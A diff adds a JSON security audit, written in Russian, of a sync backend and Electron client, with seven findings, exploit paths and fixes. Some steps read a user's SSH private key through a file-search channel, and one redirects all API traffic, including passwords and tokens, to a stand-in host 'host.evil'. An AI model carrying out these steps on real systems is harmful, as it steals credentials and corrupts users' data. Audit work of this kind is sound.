@@ -1,0 +1,162 @@
+{
+  "dimension": "rogue-client",
+  "reviewed_paths": [
+    "backend-api/src/routes/ledger.ts",
+    "backend-api/src/services/sync/syncWriteService.ts",
+    "backend-api/src/services/sync/ledgerSeqWatch.ts",
+    "electron-app/src/preload/index.ts",
+    "electron-app/src/main/ipc/register/agentActions.ts",
+    "electron-app/src/main/ipc/register/authAndSync.ts",
+    "electron-app/src/main/ipc/register/engineBulkIntake.ts",
+    "electron-app/src/main/ipc/register/files.ts",
+    "electron-app/src/main/ipc/register/e2eKeys.ts",
+    "electron-app/src/main/ipc/register/clientOps.ts",
+    "electron-app/src/main/ipc/register/mail.ts",
+    "electron-app/src/main/services/localMiniMax",
+    "backend-api/src/services/sync/ledgerTxService.ts",
+    "backend-api/src/services/sync/ledgerAuthzGuard.ts",
+    "backend-api/src/services/sync/applyPushBatch.ts",
+    "backend-api/src/services/sync/pullChangesSince.ts",
+    "backend-api/src/services/sync/pullReadFilter.ts",
+    "backend-api/src/services/sync/syncPrivacy.ts",
+    "backend-api/src/ledger/ledgerService.ts",
+    "backend-api/src/app.ts",
+    "backend-api/src/routes/files.ts",
+    "backend-api/src/services/fileAccessService.ts",
+    "backend-api/src/services/rowHistoryService.ts",
+    "shared/src/domain/ledgerAuthz.ts",
+    "shared/src/sync/dto.ts",
+    "electron-app/src/main/ipc/register/fileSearch.ts",
+    "electron-app/src/main/ipc/register/chat.ts",
+    "electron-app/src/main/ipc/pathOriginRegistry.ts",
+    "electron-app/src/main/ipc/ipcContext.ts",
+    "electron-app/src/main/ipc/sectionGate.ts",
+    "electron-app/src/main/index.ts",
+    "electron-app/src/main/services/fileSearchService.ts",
+    "electron-app/src/main/services/fileContentReader.ts",
+    "electron-app/src/main/services/fileService.ts",
+    "electron-app/src/main/services/mailService.ts",
+    "electron-app/src/main/services/clientOpsService.ts",
+    "electron-app/src/main/services/syncService.ts",
+    "electron-app/src/main/services/localMiniMaxService.ts",
+    "electron-app/src/main/services/localMiniMax/config.ts",
+    "electron-app/src/main/services/localMiniMax/agentProfile.ts",
+    "electron-app/src/main/services/localMiniMax/agentRunner.ts",
+    "electron-app/src/main/services/localMiniMax/actionBridge.ts",
+    "electron-app/src/main/services/localMiniMax/dbBridge.ts",
+    "electron-app/src/main/services/localMiniMax/agentTools/gate.ts",
+    "electron-app/src/main/services/localMiniMax/agentTools/registry.ts",
+    "electron-app/src/main/services/localMiniMax/agentTools/preparedAdd.ts",
+    "electron-app/src/main/services/localMiniMax/agentTools/prepareAddByNumbers.ts",
+    "electron-app/src/main/services/localMiniMax/agentTools/audit.ts",
+    "electron-app/src/main/services/localMiniMax/deepseekClient.ts"
+  ],
+  "not_reviewed": [
+    {
+      "path": "electron-app/src/main/services/localMiniMax/karmanPool.ts",
+      "reason": "не открывал: путь к «Карману» (токен в заголовке) вне поверхностей push/pull и IPC-моста; проверял токен через config.ts/agentProfile.ts, сам клиент пула не разбирал"
+    },
+    {
+      "path": "electron-app/src/main/services/localMiniMax/localMiniMaxEngine.ts",
+      "reason": "читал только по grep-контекстам (сборка конфига, вызов пула, фолбэк DeepSeek); пошаговый разбор цикла вопрос→ответ не делал"
+    },
+    {
+      "path": "electron-app/src/main/services/localMiniMax/agentTools/types.ts",
+      "reason": "не открывал: только типы аргументов инструмента, кода проверки в нём нет"
+    },
+    {
+      "path": "electron-app/src/preload/index.ts",
+      "reason": "прочитан не построчно (1557 строк), а адресно: механизм экспорта (contextBridge, только ipcRenderer — ни fs/spawn/exec), каналы files/sync/fileSearch/agentActions/e2eKeys; строки остальных разделов (reports/parts/ppe/notes) не просматривал"
+    },
+    {
+      "path": "backend-api/src/services/sync/ledgerSeqWatch.ts",
+      "reason": "прочитан полностью, но в вывод не вынес: потолок ожидания есть (60 с) и глобальный rate-limit покрывает эндпойнт; лимит числа одновременных ожидающих не проверял под нагрузкой (прод/стенд не трогал)"
+    }
+  ],
+  "findings": [
+    {
+      "id": "F-D01",
+      "title": "Сервер штампует last_server_seq ДО сверки конфликта: LWW-гейт на клиентском пути недостижим — скомпрометированный клиент молча откатывает чужие правки",
+      "file": "backend-api/src/services/sync/syncWriteService.ts",
+      "line": 478,
+      "severity": "high",
+      "exploit_class": "mass-assignment",
+      "exploit_path": "скомпрометированный клиент (любой аутентифицированный, у кого есть sync.use и право писать в целевую таблицу) → POST /ledger/tx/submit со строкой operations/entities/chat_messages, у которой updated_at и содержимое СТАРШЕ серверной копии → routes/ledger.ts:130 applyLedgerTxs → ledgerTxService.ts:84 partitionLedgerInputsByAuthz (authz-гейты целы) → ledgerTxService.ts:110 writeSyncChanges → syncWriteService.ts:457 signAndAppendDetailed (tx подписан, seq выдан) → syncWriteService.ts:478 incoming last_server_seq ПЕРЕЗАПИСЫВАЕТСЯ свежим номером журнала → applyPushBatch.ts:583-589 сверка «incomingSeq >= currentSeq» проходит всегда → onConflictDoUpdate (applyPushBatch.ts:1354 для operations, :859 для entities, без setWhere) перезаписывает более новую серверную строку старым содержимым → правка другого оператора откатывается по всему парку, а в журнале она выглядит как законная правка оператора-злоумышленника (актор — из сессии).",
+      "evidence": "syncWriteService.ts:471-480 — «const seq = seqByKey.get(key); if (!seq) return row; return { ...row, last_server_seq: seq };» (входной seq клиента затирается ДО сверки) + applyPushBatch.ts:583-589 — «if (incomingSeq != null && currentSeq != null) { if (incomingSeq < currentSeq) { conflicts += 1; ... } return incomingSeq >= currentSeq; }» — ветка updated_at-LWW (applyPushBatch.ts:600/607) при этом недостижима. applyPushBatch.ts:1349/1364 — «updatedAt: r.updated_at» (в PG пишется клиентское время).",
+      "recommendation": "Сверять конфликт по базовому seq, который ПРИШЁЛ в payload (хранить входной last_server_seq до подписи), а не по только что выданному; либо не перетирать входной seq в upsertsWithSeq, а серверный номер писать только в колонку таблицы. Обязателен тест на реальном пути writeSyncChanges: нынешние тесты (backend-api/src/tests/syncOperationsPush.test.ts:112) зовут applyPushBatch напрямую с клиентским seq и проверяют ветку, в проде не встречающуюся.",
+      "baseline": null
+    },
+    {
+      "id": "F-D02",
+      "title": "Модуль «Поиск по файлам»: renderer задаёт путь — главный процесс читает любой файл и отдаёт его текст (обход allowlist путей)",
+      "file": "electron-app/src/main/ipc/register/fileSearch.ts",
+      "line": 273,
+      "severity": "high",
+      "exploit_class": "secret-leak",
+      "exploit_path": "скомпрометированный renderer (XSS или подмена бандла) на машине оператора, у которого есть раздел «Производство» (sectionGate.ts:33 — префикс fileSearch:) → window.matrica.fileSearch.context({source:{id:'x',path:'C:\\\\Users\\\\u\\\\.ssh\\\\id_rsa',kind:'text'},paragraphIndex:0,count:50}) → fileSearch.ts:271-273 берёт path из аргументов renderer и зовёт readSearchContext → fileSearchService.ts:152-154 readTextLines(source.path) → fileContentReader.ts:287-295 readFile(произвольный путь) → строки файла возвращаются в renderer (до 64 МБ, fileContentReader.ts:23). Тот же приём через fileSearch:search (fileSearch.ts:242) и через fileSearch:folders:set (fileSearch.ts:408) — последний ещё и обходит каталог (индексация произвольной папки). Собственный allowlist путей программы (pathOriginRegistry.ts, June #601) эти каналы не покрывают.",
+      "evidence": "fileSearch.ts:264-274 — «ipcMain.handle('fileSearch:context', async (_e, args: { source?: FileSearchSource; ... }) => { const source = args?.source; if (!source?.path) return { ok: false, error: 'Не указан файл' }; const paragraphs = await readSearchContext(source, ...); return { ok: true, paragraphs }; })» — путь берётся из renderer; при этом комментарий самого модуля (fileSearch.ts:363-365) утверждает обратное: «пути и картинки приходят из main — renderer знает только выданные main id и не может попросить произвольный файл». fileSearchService.ts:152-154 — «if (source.kind === 'text') { const lines = await readTextLines(source.path); return lines.slice(from, from + take); }».",
+      "recommendation": "Принимать путь только из выданного main (pathOriginRegistry, как в files:upload/chat:sendFile) либо сверять source.path с сохранённым списком источников пользователя; тип файла (kind) определять в main по расширению, а не брать от renderer; для папок — то же правило (путь выдаёт только диалог выбора).",
+      "baseline": "#601 (security-hardening-2026-06, Phase 3 — allowlist путей chat:sendFile/files:upload): тот же класс «произвольный путь от клиента», но модуль fileSearch правилом не покрыт"
+    },
+    {
+      "id": "F-D03",
+      "title": "Клиент полностью управляет временем строки (updated_at без потолка): заморозка поля по LWW-гейту и подделка хронологии журнала",
+      "file": "backend-api/src/services/sync/syncWriteService.ts",
+      "line": 445,
+      "severity": "medium",
+      "exploit_class": "mass-assignment",
+      "exploit_path": "скомпрометированный клиент → push attribute_values с updated_at = 253402300799000 (год 9999) → zod-схема (shared/src/sync/dto.ts:22) ограничивает только тип, не значение → syncWriteService.ts:445-452 кладёт клиентское время и в ts транзакции, и в created_at записи журнала (ledgerService.ts:116 «createdAt: Number.isFinite(Number(t.ts)) && Number(t.ts) > 0 ? Number(t.ts) : now») → applyPushBatch.ts:1186-1198 пара-гейт LWW отныне отвергает ЛЮБУЮ легитимную правку того же поля как устаревшую (lww_rejected → клиент снимает pending → правка теряется) → значение поля заморожено правкой злоумышленника; запись в неизменяемом журнале при этом датирована вымышленной датой.",
+      "evidence": "syncWriteService.ts:444-452 — «const tsValue = Number(row.updated_at ?? ts); ... ts: Number.isFinite(tsValue) ? tsValue : ts» (ts = updated_at клиента) + applyPushBatch.ts:1187 — «if (Number.isFinite(curUpdated) && curUpdated > 0 && Number(r.updated_at ?? 0) < curUpdated) { pairLwwConflicts += 1; ... reason: LWW_REJECTED_REASON» + shared/src/sync/dto.ts:22 — «updated_at: z.number().int()» (потолка нет).",
+      "recommendation": "Ограничить updated_at/created_at разумным окном (например, |Δ| ≤ суток от серверного времени) на входе zod; в журнал всегда писать ts = серверное now, а клиентский updated_at хранить отдельной колонкой; для LWW-гейтов сравнивать с серверным временем, а не с клиентским.",
+      "baseline": null
+    },
+    {
+      "id": "F-D04",
+      "title": "/ledger/row-history без построчного гейта приватности, который есть у остальных pull-поверхностей (чат, заметки, журнал)",
+      "file": "backend-api/src/routes/ledger.ts",
+      "line": 598,
+      "severity": "medium",
+      "exploit_class": "authz",
+      "exploit_path": "любой аутентифицированный клиент → GET /ledger/row-history?table=chat_messages&row_id=<uuid> (или notes, или audit_log) → ledger.ts:592-599 применяет ТОЛЬКО makePullReadFilter (режет пароль-хэш и чувствительный PII) и не применяет построчную приватность syncPrivacy (участники комнаты / владелец заметки / свои строки журнала по логину) → listRowHistory отдаёт ВСЕ версии строки, включая содержимое. На соседних поверхностях тот же гейт есть: /state/changes (pullChangesSince.ts:387-392 — приватность режется в SQL) и /state/snapshot (ledger.ts:398-421), а решение владельца 26.11.2026 («журнал оператору виден своими строками») распространено только на них.",
+      "evidence": "ledger.ts:597-600 — «const versions = await listRowHistory(parsed.data.table, parsed.data.row_id, parsed.data.limit ?? 50); const filter = await makePullReadFilter({ id: actor.id, role: actor.role, username: String(actor.username ?? '') }); const visible = versions.filter((v) => v.row && typeof v.row === 'object' && filter(entry.syncName, v.row as Record<string, unknown>));» — против ledger.ts:283-305 (тот же /state/query с makePrivacyRowFilter) и pullReadFilter.ts:107-109 (isPullTableAllowedForRole теперь всегда true, т.е. табличного отсева больше нет вовсе).",
+      "recommendation": "Применить к /row-history ту же построчную приватность, что у остальных pull-поверхностей: getVisibleChatRoomIds/getSharedNoteIds/getOwnedNoteIds + privacyFilterForTable для audit_log (свои строки по логину) — иначе решение владельца 26.11.2026 обходится через историю.",
+      "baseline": "H1 / H1-A / H1-B (security-hardening-2026-06): гейт приватности введён на pull-поверхностях, на /row-history не применён"
+    },
+    {
+      "id": "F-D05",
+      "title": "Канал sync:config:set без гейта: renderer перенаправляет весь API-трафик клиента на свой сервер",
+      "file": "electron-app/src/main/ipc/register/authAndSync.ts",
+      "line": 337,
+      "severity": "medium",
+      "exploit_class": "privilege",
+      "exploit_path": "скомпрометированный renderer → window.matrica.sync.configSet({apiBaseUrl:'https://host.evil'}) → authAndSync.ts:341-343 адрес пишется в настройки и пробрасывается в воркер (syncProxy.ts:130-133 postMessage setApiBaseUrl) → все следующие обращения клиента (логин с паролем, /ledger/*, /files/*, refresh-токен) уходят на чужой хост, а ответы чужого сервера подмешиваются в локальную реплику (отравление синка). Адрес сохраняется в settings — компрометация переживает перезапуск. Права, режим просмотра и раздел здесь не проверяются вовсе.",
+      "evidence": "authAndSync.ts:337-345 — «ipcMain.handle('sync:config:set', async (_e, args: { apiBaseUrl: string }) => { try { const v = String(args.apiBaseUrl ?? '').trim(); if (!v) return { ok: false, error: 'apiBaseUrl is empty' }; await settingsSetString(ctx.sysDb, SettingsKey.ApiBaseUrl, v); ctx.mgr.setApiBaseUrl(v); ctx.logToFile(`sync apiBaseUrl set: ${v}`); return { ok: true }; } catch (e) { ... } });» — ни requirePermOrResult, ни isViewMode, ни проверки схемы адреса.",
+      "recommendation": "Закрыть канал гейтом по праву (например, admin.users.manage) и режимом просмотра; ограничить схему адреса (https + известный хост/allowlist домена парка) и требовать подтверждения оператора при смене адреса; смену адреса писать в журнал действий.",
+      "baseline": null
+    },
+    {
+      "id": "F-D06",
+      "title": "audit_log: подделанный клиентом актор остаётся в payload журнала (остаток June-фикса «сервер штампует actor»)",
+      "file": "backend-api/src/ledger/ledgerService.ts",
+      "line": 115,
+      "severity": "low",
+      "exploit_class": "spoofing",
+      "exploit_path": "клиент шлёт audit_log-строку с actor:'superadmin' (поле обязательно в схеме, shared/src/sync/dto.ts:70) → PG-строка получает серверного актора (applyPushBatch.ts:2011 «actor: actor.username») — здесь всё чисто, → но payload в журнале (ledgerService.ts:65/115 payloadRow → JSON.stringify(payloadRow(t))) хранит клиентский actor → /ledger/row-history (ledger.ts:597) отдаёт подделанное имя в row.actor рядом с верным actor_username, и подделка видна администратору, который читает историю.",
+      "evidence": "ledgerService.ts:64-72 — «function payloadRow(tx: LedgerSignedTx) { if (tx.row) return { ...tx.row, last_server_seq: tx.seq }; ... }» и ledgerService.ts:115 — «payloadJson: JSON.stringify(payloadRow(t)),» — в журнал уходит сырой клиентский payload; серверный актёр кладётся только в колонки (ledgerService.ts:117-118 actorUserId/actorUsername).",
+      "recommendation": "Подставлять серверного актора и в payload журнала (в payloadRow для таблицы audit_log заменять row.actor на actor.username), а не только в колонки — тогда история и строка показывают одного и того же исполнителя.",
+      "baseline": "Phase 3 (security-hardening-2026-06): «audit_log через sync — сервер штампует actor из аутентифицированной push-сессии» — закрыто для строки PG, для payload журнала остаток"
+    },
+    {
+      "id": "F-D07",
+      "title": "На клиентском push нет потолка на объём записи: 5000 транзакций на запрос × общий rate-limit → раздувание журнала и фан-аут на весь парк",
+      "file": "backend-api/src/routes/ledger.ts",
+      "line": 93,
+      "severity": "medium",
+      "exploit_class": "mass-assignment",
+      "exploit_path": "скомпрометированный клиент с правом sync.use → цикл POST /ledger/tx/submit по 5000 разнородных строк (потолок — только .max(5000) на запрос) → каждая транзакция подписывается и получает свой seq (ledgerService.ts:103 nextval по числу payload'ов) → журнал растёт на миллионы строк, и каждый клиент парка обязан их вытянуть и расшифровать ( задокументированный инцидент 03.11.2026 — 3.6 млн записей от одной машины за сутки). Единственные ограничители: 5000 на запрос и глобальный лимит 600 req/мин на IP (app.ts:95-100).",
+      "evidence": "routes/ledger.ts:91-98 — «txs: z.array(txSchema).min(1).max(5000)» (потолка на строку в батче нет) + app.ts:94-100 — «const globalLimiter = rateLimit({ windowMs: 60_000, limit: Number(process.env.MATRICA_RATE_LIMIT_GLOBAL ?? 600) ...})» (потолок на запросы, не на строки) + syncWriteService.ts:440-455 (подпись и нумерация каждой строки).",
+      "recommendation": "Ввести бюджет строк на client_id (в час/сутки) с ответом по исчерпании, снизить потолок батча для повторяющихся строк, троттлинить push и писать факт отказа в аудит.",
+      "baseline": "Phase 3 (security-hardening-2026-06): «Bulk-export: потолок объёма + троттлинг + запись факта экспорта в аудит» — сделано только для выгрузок отчётов, для клиентского push-потолка нет"
+    }
+  ]
+}
